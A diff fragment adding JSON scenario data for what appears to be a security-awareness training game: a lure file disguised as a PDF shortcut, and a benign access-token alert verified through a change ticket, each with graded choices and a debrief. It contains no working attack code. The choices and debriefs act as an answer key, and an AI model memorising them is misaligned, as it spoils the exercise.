+                "label": "Eject drive",
+                "lines": []
+              },
+              {
+                "id": "report-file",
+                "control": "files.report",
+                "arg": "Salary review (safe copy).pdf.lnk",
+                "choiceKey": "a",
+                "label": "Report file",
+                "lines": []
+              },
+              {
+                "id": "open",
+                "control": "files.open",
+                "arg": "Salary review (safe copy).pdf.lnk",
+                "choiceKey": "b",
+                "label": "Open safe copy",
+                "lines": []
+              },
+              {
+                "id": "delete",
+                "control": "files.delete",
+                "arg": "Salary review (safe copy).pdf.lnk",
+                "choiceKey": "c",
+                "label": "Delete file",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Eject the drive and report the file.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Open the 'safe copy' to see the salary file.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Delete the new file and carry on.",
+                "reaction": ""
+              }
+            ],
+            "condition": {
+              "after": "D",
+              "choiceKeys": [
+                "a"
+              ]
+            }
+          }
+        ]
+      },
+      "otherwise": {
+        "id": "software-engineer-admin-pc-alert-twin",
+        "isAttack": false,
+        "difficulty": "high",
+        "title": "The token you didn't make",
+        "debrief": "Real: platform automation created it under CHG-1215. Habit: check where it came from, then keep it, as you did.",
+        "setting": "{{now.weekday}}, 11:40. You're back from the release call.",
+        "message": "A notice pops up on your PC.",
+        "beats": [
+          {
+            "when": "11:40",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "CodeHost — A new personal access token was added",
+            "artifact": {
+              "from": "CodeHost",
+              "replyTo": "",
+              "subject": "A new personal access token was added",
+              "body": "A new personal access token was added to your account.\n\nTokens with workflow scope can push to protected branches. Unreviewed tokens stay active.\n\n[Review token]   [Keep]   [Revoke]",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "token.created",
+                "label": "Token details: created from",
+                "value": "Platform automation (CHG-1215), 08:30"
+              },
+              {
+                "key": "verify.1",
+                "label": "Change calendar",
+                "value": "CHG-1215: CI cache tokens for engineers, {{now.weekday}} 08:30."
+              },
+              {
+                "key": "verify.2",
+                "label": "Security on-call, 555-0105 (you dial)",
+                "value": "Security: That's CHG-1215. Keep it."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "token.created",
+                "find": "CHG-1215",
+                "note": "Created under a change you can look up."
+              }
+            ],
+            "records": [
+              {
+                "app": "work",
+                "table": "codehost",
+                "id": "token-ci-cache",
+                "title": "Token 'ci-cache' (repo, workflow)",
+                "status": "Active",
+                "fields": [],
+                "actions": [
+                  {
+                    "key": "keep",
+                    "value": "Keep token"
+                  },
+                  {
+                    "key": "revoke",
+                    "value": "Revoke token"
+                  },
+                  {
+                    "key": "revokeAll",
+                    "value": "Revoke all my tokens"
+                  },
+                  {
+                    "key": "changePassword",
+                    "value": "Change password"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "changes",
+                "id": "CHG-1215",
+                "title": "CI cache tokens for engineers",
+                "status": "In progress",
+                "fields": [],
+                "actions": [
+                  {
+                    "key": "linkToken",
+                    "value": "Link to CHG-1215"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Security on-call",
+                "number": "555-0105"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "That's CHG-1215. Keep it."
+              }
+            ],
+            "actions": [
+              {
+                "id": "revoke-all",
+                "control": "work.action",
+                "arg": "token-ci-cache.revokeAll",
+                "choiceKey": "a",
+                "label": "Revoke all my tokens",
+                "lines": []
+              },
+              {
+                "id": "keep",
+                "control": "work.action",
+                "arg": "token-ci-cache.keep",
+                "choiceKey": "b",
+                "label": "Keep token",
+                "lines": []
+              },
+              {
+                "id": "link",
+                "control": "work.action",
+                "arg": "CHG-1215.linkToken",
+                "choiceKey": "b",
+                "label": "Link to CHG-1215",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Revoke every token on my account to be safe.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Keep it and link CHG-1215 on the token.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    }
+  ]
+}
